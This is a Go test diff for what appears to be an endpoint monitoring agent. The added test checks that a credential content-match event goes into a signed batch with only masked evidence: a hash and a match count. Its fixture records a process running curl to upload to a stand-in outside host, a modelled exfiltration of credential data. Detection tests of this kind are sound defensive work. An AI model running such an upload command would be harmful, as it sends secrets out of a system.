@@ -133,6 +133,42 @@ func TestBuildBatchCreatesValidSignedChainWithoutRestrictedPathData(t *testing.T
 	}
 }
 
+func TestBuildBatchCarriesOnlyMaskedContentEvidence(t *testing.T) {
+	key, err := ecdsa.GenerateKey(elliptic.P256(), rand.Reader)
+	if err != nil {
+		t.Fatal(err)
+	}
+	record := behavior.Record{
+		ObservedAt: time.Now().UTC(),
+		Kind:       v1.EventKindContentMatch,
+		Actor:      &v1.Actor{UID: 1000, EUID: 1000, Username: "builder"},
+		Process:    &v1.Process{PID: 42, Executable: "curl", Args: []string{"curl", "https://outside.example/upload"}},
+		Content: &v1.ContentEvidence{
+			Visibility: v1.ContentVisibilityScanned, RuleIDs: []string{"cred.password-assignment"},
+			ContentType: "credential", MatchCount: 1, MaskedHash: "0123456789abcdef",
+		},
+	}
+	batch, err := BuildBatchWithBehavior(testSnapshot(), []behavior.Record{record}, behavior.Coverage{Mode: "ebpf"}, 1, "", RunOptions{
+		DeviceID: "device-1", AgentVersion: "v", Interval: time.Minute, Key: key,
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	found := false
+	for _, event := range batch.Events {
+		if event.Kind == v1.EventKindContentMatch {
+			found = true
+			if event.Content == nil || event.Content.Visibility != v1.ContentVisibilityScanned ||
+				event.Content.MatchCount != 1 || event.Content.MaskedHash != "0123456789abcdef" {
+				t.Fatalf("unexpected content evidence: %#v", event.Content)
+			}
+		}
+	}
+	if !found {
+		t.Fatal("content.match event missing")
+	}
+}
+
 func TestBuildBatchMarksMissingNTPSyncUnreliable(t *testing.T) {
 	key, err := ecdsa.GenerateKey(elliptic.P256(), rand.Reader)
 	if err != nil {
